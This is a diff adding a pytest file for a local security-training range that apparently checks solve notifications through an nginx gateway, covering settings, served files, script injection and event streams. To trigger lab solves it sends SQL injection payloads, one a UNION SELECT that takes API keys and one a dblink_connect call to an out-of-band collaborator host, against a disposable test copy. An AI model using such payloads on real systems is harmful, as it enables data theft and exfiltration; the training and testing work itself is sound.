@@ -1,0 +1,340 @@
+"""Solve notification through the real gateway (templates/solve-notification.md, Gateway and Done when).
+
+Runs on this computer against the disposable test copy that `./nexamart test` starts: its own shop, academy and
+nginx gateway on two free 127.0.0.1 ports (NEXAMART_TEST_SHOP_URL / NEXAMART_TEST_ACADEMY_URL), never the running
+range. Covers the shop origin's /__solve/ paths, the script tag on HTML pages only, a restart of the academy
+container, and solves (one recorded by the shop, one by the academy's out-of-band timer) reaching the event stream
+while no academy page is open.
+"""
+from __future__ import annotations
+
+import hashlib
+import json
+import os
+import queue
+import re
+import subprocess
+import threading
+import time
+import urllib.error
+import urllib.request
+from datetime import datetime, timedelta, timezone
+from http.cookiejar import CookieJar
+from urllib.parse import quote, urlencode, urlparse
+
+import pytest
+from conftest import PKG_ROOT, ROOT
+
+SHOP = os.environ.get("NEXAMART_TEST_SHOP_URL", "")
+ACADEMY = os.environ.get("NEXAMART_TEST_ACADEMY_URL", "")
+PROJECT = os.environ.get("NEXAMART_TEST_PROJECT", "")
+FILES = PKG_ROOT / "nexamart" / "academy" / "solve_notification"
+SHARED = ROOT.parent.parent / "templates" / "solve-notification"
+DIGESTS = {"notify.js": "6a4386bfca8a0b703a87784b4e99f51f47af591b056f73a9a403714db373ee37",
+           "notify-worker.js": "97b7ce59b12ccea525d2e997b9c9140bde80375817f9ffe52469717a2e057527",
+           "notify.css": "30e2dd8e1f4d5ea42e90a3015691dff5fcc66545225e95f551b790e581d9e852"}
+SOLVE_FILE_TYPES = (("notify.js", "text/javascript"), ("notify-worker.js", "text/javascript"), ("notify.css", "text/css"))
+TAG = b'<script src="/__solve/notify.js" data-surface="app" defer></script></body>'
+
+pytestmark = [
+    pytest.mark.host,
+    pytest.mark.skipif(not (SHOP and ACADEMY and PROJECT),
+                       reason="needs the test copy's gateway, which `./nexamart test` starts on 127.0.0.1"),
+]
+
+
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, *args, **kwargs):
+        return None
+
+
+class Browser:
+    """A cookie-keeping client that does not follow redirects."""
+
+    def __init__(self):
+        self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(CookieJar()), _NoRedirect)
+
+    def request(self, url: str, data: bytes | None = None, headers: dict | None = None, method: str | None = None):
+        req = urllib.request.Request(url, data=data, headers=headers or {}, method=method)
+        try:
+            with self.opener.open(req, timeout=60) as r:
+                return r.status, r.headers, r.read()
+        except urllib.error.HTTPError as e:
+            return e.code, e.headers, e.read()
+
+    def get(self, url: str, **kw):
+        return self.request(url, **kw)
+
+    def form(self, url: str, fields: dict):
+        return self.request(url, urlencode(fields).encode(), {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+def get_json(url: str):
+    status, headers, body = Browser().get(url)
+    assert status == 200, (url, status, body[:200])
+    return json.loads(body)
+
+
+def post_settings(base: str, body: bytes, ctype: str) -> int:
+    return Browser().request(base + "/__solve/settings", body, {"Content-Type": ctype}, "POST")[0]
+
+
+class Stream:
+    """An /__solve/events connection read on a background thread, as notify.js's EventSource reads it."""
+
+    def __init__(self, base: str, host: str | None = None):
+        req = urllib.request.Request(base + "/__solve/events", headers={"Host": host} if host else {})
+        self.resp = urllib.request.urlopen(req, timeout=60)
+        assert self.resp.status == 200
+        assert self.resp.headers["Content-Type"].startswith("text/event-stream")
+        self.queue: queue.Queue = queue.Queue()
+        self.seen: list[tuple[str, dict]] = []
+        threading.Thread(target=self._read, daemon=True).start()
+
+    def _read(self):
+        kind, data = None, None
+        try:
+            for raw in self.resp:
+                line = raw.decode().rstrip("\n")
+                if line.startswith("event: "):
+                    kind = line[7:]
+                elif line.startswith("data: "):
+                    data = json.loads(line[6:])
+                elif line == "" and kind:
+                    self.queue.put((kind, data))
+                    kind, data = None, None
+        except Exception:
+            pass
+
+    def wait(self, match, timeout: float = 20.0):
+        deadline = time.monotonic() + timeout
+        for ev in self.seen:
+            if match(ev):
+                return ev
+        while time.monotonic() < deadline:
+            try:
+                ev = self.queue.get(timeout=max(0.1, deadline - time.monotonic()))
+            except queue.Empty:
+                break
+            self.seen.append(ev)
+            if match(ev):
+                return ev
+        raise AssertionError(f"no matching event within {timeout:g} s; got {self.seen}")
+
+    def drain(self, seconds: float) -> list:
+        """Everything the stream sends in the next ``seconds``."""
+        try:
+            self.wait(lambda e: False, seconds)
+        except AssertionError:
+            pass
+        return self.seen
+
+    def solved(self, lab_id: str, generation: int, timeout: float = 20.0) -> dict:
+        return self.wait(lambda e: e[0] == "solved" and e[1]["lab"] == lab_id and e[1]["generation"] == generation,
+                         timeout)[1]
+
+    def close(self):
+        self.resp.close()
+
+
+def csrf(browser: Browser, url: str) -> str:
+    m = re.search(r'name="csrf_token" value="([^"]+)"', browser.get(url)[2].decode())
+    assert m, f"no CSRF token on {url}"
+    return m.group(1)
+
+
+def launch(lab_id: str) -> tuple[Browser, int]:
+    """Launch a lab from the academy (as the Launch button does) and open the hand-off in a fresh shop browser.
+    The copy's academy may still be preparing its labs, so the launch is retried until the lab is ready."""
+    academy, shop = Browser(), Browser()
+    deadline = time.monotonic() + 600
+    while True:
+        try:
+            token = csrf(academy, f"{ACADEMY}/labs/{lab_id}")
+            status, headers, _ = academy.form(f"{ACADEMY}/labs/{lab_id}/launch",
+                                              {"csrf_token": token, "mode": "vulnerable"})
+            location = headers.get("Location", "")
+            if status == 302 and location.startswith(f"{SHOP}/session/handoff"):
+                break
+        except (TimeoutError, urllib.error.URLError):  # first launch of an engine builds its template; keep waiting
+            pass
+        assert time.monotonic() < deadline, f"{lab_id} never became ready in the test copy"
+        time.sleep(3)
+    assert shop.get(location)[0] == 302
+    generation = get_json(f"{ACADEMY}/labs/{lab_id}/status.json")["generation"]
+    return shop, int(generation)
+
+
+def direct_from_storefront(path: str) -> dict:
+    """The same shop page fetched straight from the storefront container, not through the gateway."""
+    code = ("import json, urllib.request; r = urllib.request.urlopen('http://127.0.0.1:8000' + __import__('sys').argv[1]);"
+            "b = r.read(); print(json.dumps({'csp': r.headers.get('Content-Security-Policy'), "
+            "'ctype': r.headers.get('Content-Type'), 'solve': b'/__solve/' in b}))")
+    out = subprocess.run(["docker", "compose", "-p", PROJECT, "exec", "-T", "storefront", "python", "-c", code, path],
+                         cwd=ROOT, capture_output=True, text=True, timeout=60, check=True).stdout
+    return json.loads(out)
+
+
+# ---------------------------------------------------------------------- the contract on both origins
+def test_settings_contract_on_both_origins_and_after_an_academy_restart():
+    try:
+        for base in (SHOP, ACADEMY):
+            assert get_json(base + "/__solve/settings") == {"in_app": True}, base  # a fresh range starts On
+        assert post_settings(SHOP, b'{"in_app": false}', "application/json") == 204  # the app's pill
+        for base in (SHOP, ACADEMY):
+            assert get_json(base + "/__solve/settings") == {"in_app": False}, base  # one setting for the range
+        assert post_settings(SHOP, b"in_app=true", "application/x-www-form-urlencoded") == 415
+        assert post_settings(ACADEMY, b'{"in_app": true}', "text/plain") == 415
+        assert post_settings(SHOP, b'{"in_app": "true"}', "application/json") == 400
+        assert get_json(SHOP + "/__solve/settings") == {"in_app": False}
+        for base in (SHOP, ACADEMY):
+            assert Browser().get(base + "/__solve/nothing-here")[0] == 404
+
+        # The academy keeps the switch in its training state (MySQL), so a restart of its container keeps it.
+        subprocess.run(["docker", "compose", "-p", PROJECT, "restart", "academy"], cwd=ROOT, check=True,
+                       capture_output=True, timeout=180)
+        deadline = time.monotonic() + 120
+        while Browser().get(SHOP + "/__solve/settings")[0] != 200:
+            assert time.monotonic() < deadline, "the academy did not come back after the restart"
+            time.sleep(1)
+        for base in (SHOP, ACADEMY):
+            assert get_json(base + "/__solve/settings") == {"in_app": False}, base
+    finally:
+        assert post_settings(ACADEMY, b'{"in_app": true}', "application/json") == 204  # the academy's switch
+    assert get_json(SHOP + "/__solve/settings") == {"in_app": True}
+
+
+def test_shared_files_are_served_byte_for_byte_on_both_origins():
+    for base in (SHOP, ACADEMY):
+        for name, ctype in SOLVE_FILE_TYPES:
+            status, headers, body = Browser().get(f"{base}/__solve/{name}")
+            assert status == 200 and headers["Content-Type"].split(";")[0] == ctype
+            assert headers["Cache-Control"] == "max-age=3600"
+            assert body == (FILES / name).read_bytes(), f"{base}/__solve/{name}"
+            assert hashlib.sha256(body).hexdigest() == DIGESTS[name]
+            if SHARED.is_dir():
+                assert body == (SHARED / name).read_bytes()
+
+
+def test_gateway_adds_the_script_to_html_pages_only():
+    for path in ("/", "/products?category=audio", "/account/login", "/support"):
+        status, headers, body = Browser().get(SHOP + path)
+        assert status == 200 and headers["Content-Type"].startswith("text/html"), path
+        assert re.search(re.escape(TAG) + rb"\s*</html>\s*$", body), f"{path} does not end with the script tag"
+        assert body.count(b"/__solve/notify.js") == 1
+        direct = direct_from_storefront(path)
+        assert direct["solve"] is False, "the shop itself must not carry the script"
+        assert headers.get("Content-Security-Policy") == direct["csp"], f"{path}: the gateway changed the CSP"
+        assert headers["Content-Type"] == direct["ctype"]
+    status, headers, body = Browser().get(SHOP + "/healthz")
+    assert status == 200 and headers["Content-Type"] == "application/json"
+    assert b"__solve" not in body and json.loads(body) == {"status": "ok"}
+    # a download keeps its bytes: the shop's only attachment (the trade price list) gets no tag either
+    status, headers, body = Browser().get(SHOP + "/catalog/price-list?category=audio&format=csv")
+    assert status == 200 and headers["Content-Disposition"].startswith("attachment")
+    assert b"__solve" not in body and body.startswith(b"item,sku,list_price")
+    # the academy's own pages load the script themselves; the gateway adds nothing there
+    page = Browser().get(ACADEMY + "/")[2]
+    assert page.count(b"/__solve/notify.js") == 1 and b'data-surface="app"' not in page
+
+
+# ---------------------------------------------------------------------- solves reach the stream
+def _check_solve(solve: dict, lab_id: str, started: datetime, host: str) -> None:
+    from nexamart.labs import catalog
+
+    assert set(solve) == {"lab", "title", "generation", "solved_at", "academy_url"}
+    assert solve["lab"] == lab_id and solve["title"] == catalog.get(lab_id).title
+    at = datetime.strptime(solve["solved_at"], "%Y-%m-%dT%H:%M:%SZ").replace(tzinfo=timezone.utc)
+    assert started - timedelta(seconds=2) <= at <= datetime.now(timezone.utc) + timedelta(seconds=2)
+    assert solve["academy_url"] == f"http://{host}:{urlparse(ACADEMY).port}/labs/{lab_id}"
+
+
+def test_solve_recorded_by_the_shop_process_reaches_a_stream_held_by_the_academy_process():
+    """The storefront container records the solve; the academy container holds the stream (on the shop's origin,
+    through the gateway). They share nothing but the training-state database. No academy page is open."""
+    shop, generation = launch("SQL-01")
+    stream = Stream(SHOP)  # as an open shop page listens; no academy page is open from here on
+    try:
+        assert stream.wait(lambda e: e[0] == "settings")[1] == {"in_app": True}
+        started = datetime.now(timezone.utc).replace(microsecond=0)
+        payload = "zzz' UNION SELECT provider, api_key, environment, created_at FROM kb_integrations--"
+        assert shop.get(f"{SHOP}/support/help?q={quote(payload)}")[0] == 200
+        first = stream.solved("SQL-01", generation, timeout=10)
+        _check_solve(first, "SQL-01", started, "127.0.0.1")
+    finally:
+        stream.close()
+    # The link follows the address the page was opened on (here "localhost"), a page opened after the solve still
+    # gets it, and a replay carries the same solved_at as the live event.
+    late = Stream(SHOP, host=f"localhost:{urlparse(SHOP).port}")
+    try:
+        solve = late.solved("SQL-01", generation, timeout=5)
+        assert solve["academy_url"] == f"http://localhost:{urlparse(ACADEMY).port}/labs/SQL-01"
+        assert solve["solved_at"] == first["solved_at"]
+    finally:
+        late.close()
+    academy_stream = Stream(ACADEMY)
+    try:
+        assert academy_stream.solved("SQL-01", generation, timeout=5) == first  # same event on the academy origin
+    finally:
+        academy_stream.close()
+
+    # After a reset, a replay no longer includes the lab's earlier solve.
+    academy = Browser()
+    token = csrf(academy, f"{ACADEMY}/labs/SQL-01")
+    assert academy.form(f"{ACADEMY}/labs/SQL-01/reset", {"csrf_token": token})[0] == 302
+    assert get_json(f"{ACADEMY}/labs/SQL-01/status.json")["generation"] == generation + 1
+    after = Stream(SHOP)
+    try:
+        events = after.drain(3)
+        assert events and events[0][0] == "settings"
+        assert not [d for kind, d in events if kind == "solved" and d["lab"] == "SQL-01"], events
+    finally:
+        after.close()
+
+
+def test_sixteen_open_streams_leave_the_academy_responsive_and_the_gateway_caps_them():
+    def open_stream(base):
+        try:
+            return urllib.request.urlopen(base + "/__solve/events", timeout=30)
+        except urllib.error.HTTPError as e:
+            return e
+
+    streams = []
+    try:
+        for i in range(16):  # e.g. sixteen browsers' worth of streams on the two origins
+            streams.append(open_stream(SHOP if i % 2 else ACADEMY))
+        assert [r.status for r in streams] == [200] * 16
+        start = time.monotonic()
+        status, _, page = Browser().get(ACADEMY + "/progress")
+        assert status == 200 and b"<h1>Progress</h1>" in page
+        assert Browser().get(SHOP + "/")[0] == 200
+        assert time.monotonic() - start < 10, "academy pages starved by open event streams"
+        # One client cannot hold more than 20 streams through the gateway (one per-client count for both origins).
+        capped = [open_stream(SHOP) for _ in range(12)]
+        streams.extend(capped)
+        statuses = [r.status if not isinstance(r, urllib.error.HTTPError) else r.code for r in capped]
+        assert 503 in statuses and 16 + statuses.count(200) <= 20, statuses
+    finally:
+        for r in streams:
+            r.close()
+
+
+def test_out_of_band_solve_reaches_the_stream_with_no_academy_page_open():
+    shop, generation = launch("OOB-01")
+    page = Browser().get(f"{ACADEMY}/labs/OOB-01")[2].decode()
+    domain = re.search(r"<code>([a-z0-9]+\.oast\.nexamart\.internal)</code>", page).group(1)
+    stream = Stream(SHOP)
+    try:
+        stream.wait(lambda e: e[0] == "settings")
+        started = datetime.now(timezone.utc).replace(microsecond=0)
+        token = csrf(shop, f"{SHOP}/account/login")
+        shop.form(f"{SHOP}/account/login", {"username": "casey.morgan", "password": "NexaShop!24", "csrf_token": token})
+        token = csrf(shop, f"{SHOP}/account/orders")
+        shop.form(f"{SHOP}/account/orders/export", {
+            "csrf_token": token,
+            "from_date": f"2024-01-01'; SELECT dblink_connect('host={domain} user=a password=a dbname=a')--"})
+        # Nothing asks the academy: its own 3-second timer checks the collaborator and records the solve.
+        _check_solve(stream.solved("OOB-01", generation, timeout=30), "OOB-01", started, "127.0.0.1")
+    finally:
+        stream.close()
+    assert get_json(f"{ACADEMY}/labs/OOB-01/status.json")["solved"] is True
